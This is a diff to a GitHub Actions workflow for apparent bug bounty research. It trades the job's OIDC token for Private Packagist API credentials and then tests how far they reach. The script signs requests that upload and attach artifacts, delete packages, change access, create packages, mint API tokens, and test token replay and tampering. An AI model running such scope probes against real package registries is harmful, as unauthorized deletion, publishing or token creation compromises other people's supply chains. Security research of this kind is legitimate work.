@@ -7,98 +7,98 @@ jobs:
   exchange:
     runs-on: ubuntu-latest
     steps:
-      - name: Exchange OIDC token with Private Packagist (bug bounty PoC, own test org)
+      - name: Scope test for the Private Packagist publish credential (bug bounty research, own test org)
         run: |
           set -u
-          ORG=bb-research-a; PKG=bb-bugbounty-packagist-poc/poc-pub
+          ORG=bb-research-a
+          PKG=bb-bugbounty-packagist-poc/poc-pub
           AUD=$(curl -s "https://packagist.com/api/oidc/audience/$ORG" | sed -E 's/.*"audience":"([^"]+)".*/\1/')
-          echo "aud=$AUD"
           TOK=$(curl -s -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$AUD" | sed -E 's/.*"value":"([^"]+)".*/\1/')
-          echo "oidc_token_len=${#TOK}"
-          python3 - "$TOK" "$ORG" "$PKG" <<'PY'
-          import sys, json, time, os, hmac, hashlib, base64, urllib.request, urllib.error, urllib.parse
-          tok, org, pkg = sys.argv[1], sys.argv[2], sys.argv[3]
-          def req(url, method="POST", body=None, auth=None):
-              h = {"User-Agent": "bb-research-poc", "Accept": "application/json"}
-              if auth: h["Authorization"] = auth
-              data = None
-              if body is not None:
-                  data = json.dumps(body).encode(); h["Content-Type"] = "application/json"
-              r = urllib.request.Request(url, data=data, headers=h, method=method)
-              try:
-                  resp = urllib.request.urlopen(r, timeout=40); return resp.status, resp.read().decode("utf-8", "replace")
-              except urllib.error.HTTPError as e:
-                  return e.code, e.read().decode("utf-8", "replace")
+          echo "aud=$AUD oidc_token_len=${#TOK}"
+          export OIDC_TOK="$TOK" ORG PKG
+          cat > /tmp/pp_scope.py <<'PYEOF'
+          import sys, json, time, os, hmac, hashlib, base64, io, zipfile, urllib.request, urllib.error, urllib.parse
+          tok, org, pkg = os.environ["OIDC_TOK"], os.environ["ORG"], os.environ["PKG"]
+
           def red(s):
               try:
                   d = json.loads(s)
                   for k in ("key", "secret"):
-                      if k in d: d[k] = "<len %d prefix %s>" % (len(d[k]), d[k][:8])
-                  return json.dumps(d)[:400]
+                      if k in d:
+                          d[k] = "<len %d>" % len(d[k])
+                  return json.dumps(d)[:300]
               except Exception:
                   return s[:300]
-          base = "https://packagist.com/api/oidc/token-exchange/%s/%s" % (org, pkg)
-          s1, b1 = req(base, auth="Bearer " + tok)
-          print("exchange1:", s1, red(b1))
-          s2, b2 = req(base, auth="Bearer " + tok)
-          print("exchange2 (replay OIDC sama):", s2, red(b2))
-          s3, b3 = req("https://packagist.com/api/oidc/token-exchange/bb-research-b/%s" % pkg, auth="Bearer " + tok)
-          print("exchange3 (path org lain):", s3, red(b3))
-          s4, b4 = req(base, auth="Bearer " + tok[:-8] + "AAAAAAAA")
-          print("exchange4 (OIDC dimodifikasi):", s4, red(b4))
+
+          def hdr(method, path, body=None, raw=None, key=None, secret=None):
+              key = key or globals().get("key")
+              secret = secret or globals().get("secret")
+              ts = str(int(time.time()))
+              cn = os.urandom(20).hex()
+              params = {"timestamp": ts, "cnonce": cn, "key": key, "version": "2", "query": ""}
+              if raw is not None:
+                  params["body"] = raw.decode("latin-1")
+              elif body is not None:
+                  params["body"] = json.dumps(body)
+              items = sorted(params.items(), key=lambda kv: kv[0])
+              NL = chr(10)
+              sts = method + NL + "packagist.com" + NL + path + NL + "&".join(
+                  urllib.parse.quote(k, safe="") + "=" + urllib.parse.quote(v, safe="") for k, v in items)
+              sig = base64.b64encode(hmac.new(secret.encode("utf-8"), sts.encode("utf-8"), hashlib.sha256).digest()).decode()
+              return "PACKAGIST-HMAC-SHA256 Key=%s, Timestamp=%s, Cnonce=%s, Version=2, Signature=%s" % (key, ts, cn, sig)
+
+          def call(url, method="GET", body=None, raw=None, extra=None, auth=None):
+              h = {"User-Agent": "bb-research-poc", "Accept": "application/json"}
+              p = urllib.parse.urlsplit(url).path
+              if auth is None:
+                  auth = hdr(method, p, body, raw)
+              h["Authorization"] = auth
+              data = raw if raw is not None else (json.dumps(body).encode() if body is not None else None)
+              if raw is not None:
+                  h["Content-Type"] = "application/zip"
+              elif body is not None:
+                  h["Content-Type"] = "application/json"
+              if extra:
+                  h.update(extra)
+              r = urllib.request.Request(url, data=data, headers=h, method=method)
+              try:
+                  resp = urllib.request.urlopen(r, timeout=40)
+                  return resp.status, resp.read().decode("utf-8", "replace")
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode("utf-8", "replace")
+
+          s, b = call("https://packagist.com/api/oidc/token-exchange/%s/%s" % (org, pkg), "POST", auth="Bearer " + tok)
+          print("exchange1:", s, red(b))
+          d = json.loads(b) if s == 200 else {}
+          if "key" not in d:
+              sys.exit(0)
+          key, secret = d["key"], d["secret"]
+          zbuf = io.BytesIO()
+          with zipfile.ZipFile(zbuf, "w") as z:
+              z.writestr("composer.json", json.dumps({"name": pkg, "version": "1.0." + str(int(time.time()) % 1000), "type": "library"}))
+          zbytes = zbuf.getvalue()
+          s, b = call("https://packagist.com/api/packages/artifacts/", "POST", raw=zbytes, extra={"X-FILENAME": "poc-pub-scope.zip"})
+          print("publish1 upload artefak:", s, red(b)[:200])
           try:
-              d = json.loads(b1)
+              aid = json.loads(b).get("id")
           except Exception:
-              d = {}
-          if "key" in d and "secret" in d:
-              key, secret = d["key"], d["secret"]
-              def hdr(method, path, body=None, raw=None):
-                  ts = str(int(time.time())); cn = os.urandom(20).hex()
-                  params = {"timestamp": ts, "cnonce": cn, "key": key, "version": "2", "query": ""}
-                  if raw is not None: params["body"] = raw.decode("latin-1")
-                  elif body is not None: params["body"] = json.dumps(body)
-                  items = sorted(params.items(), key=lambda p: p[0])
-                  sts = method + "
-packagist.com
-" + path + "
-" + "&".join(urllib.parse.quote(k, safe="") + "=" + urllib.parse.quote(v, safe="") for k, v in items)
-                  sig = base64.b64encode(hmac.new(secret.encode(), sts.encode("utf-8"), hashlib.sha256).digest()).decode()
-                  return "PACKAGIST-HMAC-SHA256 Key=%s, Timestamp=%s, Cnonce=%s, Version=2, Signature=%s" % (key, ts, cn, sig)
-              def req(url, method="POST", body=None, raw=None, extra=None):
-                  h = {"User-Agent": "bb-research-poc", "Accept": "application/json"}
-                  p = urllib.parse.urlsplit(url).path
-                  h["Authorization"] = hdr(method, p, body, raw)
-                  data = raw if raw is not None else (json.dumps(body).encode() if body is not None else None)
-                  if raw is not None: h["Content-Type"] = "application/zip"
-                  elif body is not None: h["Content-Type"] = "application/json"
-                  if extra: h.update(extra)
-                  r = urllib.request.Request(url, data=data, headers=h, method=method)
-                  try:
-                      resp = urllib.request.urlopen(r, timeout=40); return resp.status, resp.read().decode("utf-8", "replace")
-                  except urllib.error.HTTPError as e:
-                      return e.code, e.read().decode("utf-8", "replace")
-              import zipfile, io
-              zbuf = io.BytesIO()
-              with zipfile.ZipFile(zbuf, "w") as z:
-                  z.writestr("composer.json", json.dumps({"name": "bb-bugbounty-packagist-poc/poc-pub", "version": "1.0." + str(int(time.time()) % 1000), "type": "library"}))
-              zbytes = zbuf.getvalue()
-              s, b = req("https://packagist.com/api/packages/artifacts/", raw=zbytes, extra={"X-FILENAME": "poc-pub-scope.zip"})
-              print("publish1 upload artefak:", s, red(b)[:160])
-              try: aid = json.loads(b).get("id")
-              except Exception: aid = None
-              if aid:
-                  s, b = req("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-pub/artifacts/", body={"artifactIds": [aid]})
-                  print("publish2 attach ke paket KONFIGURASI:", s, red(b)[:160])
-                  s, b = req("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-other/artifacts/", body={"artifactIds": [aid]})
-                  print("scope attach ke paket LAIN (poc-other):", s, red(b)[:160])
-              s, b = req("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-other/", "DELETE")
-              print("scope DELETE paket lain:", s, red(b)[:160])
-              s, b = req("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-pub/", "DELETE")
-              print("scope DELETE paket konfigurasi:", s, red(b)[:160])
-              s, b = req("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-pub/", "PUT", {"defaultSubrepositoryAccess": "no-access"})
-              print("scope PUT paket konfigurasi:", s, red(b)[:160])
-              s, b = req("https://packagist.com/api/packages/", "POST", {"repoType": "artifact", "artifactIds": [aid or 0]})
-              print("scope POST /api/packages/ (buat paket baru):", s, red(b)[:160])
-              s, b = req("https://packagist.com/api/suborganizations/", "GET")
-              print("scope GET /api/suborganizations/:", s, red(b)[:160])
-          PY
+              aid = None
+          if aid:
+              s, b = call("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-pub/artifacts/", "POST", body={"artifactIds": [aid]})
+              print("publish2 attach ke paket KONFIGURASI:", s, red(b)[:200])
+              s, b = call("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-other/artifacts/", "POST", body={"artifactIds": [aid]})
+              print("scope attach ke paket LAIN (poc-other):", s, red(b)[:200])
+          s, b = call("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-other/", "DELETE")
+          print("scope DELETE paket lain:", s, red(b)[:200])
+          s, b = call("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-pub/", "DELETE")
+          print("scope DELETE paket konfigurasi:", s, red(b)[:200])
+          s, b = call("https://packagist.com/api/packages/bb-bugbounty-packagist-poc%2Fpoc-pub/", "PUT", {"defaultSubrepositoryAccess": "no-access"})
+          print("scope PUT paket konfigurasi:", s, red(b)[:200])
+          s, b = call("https://packagist.com/api/packages/", "POST", {"repoType": "artifact", "artifactIds": [aid or 0]})
+          print("scope POST /api/packages/ (buat paket baru):", s, red(b)[:200])
+          s, b = call("https://packagist.com/api/suborganizations/", "GET")
+          print("scope GET /api/suborganizations/:", s, red(b)[:200])
+          s, b = call("https://packagist.com/api/tokens/", "POST", {"description": "bb-tp-scope", "access": "read", "teamId": 358295})
+          print("scope POST /api/tokens/:", s, red(b)[:200])
+          PYEOF
+          python3 /tmp/pp_scope.py
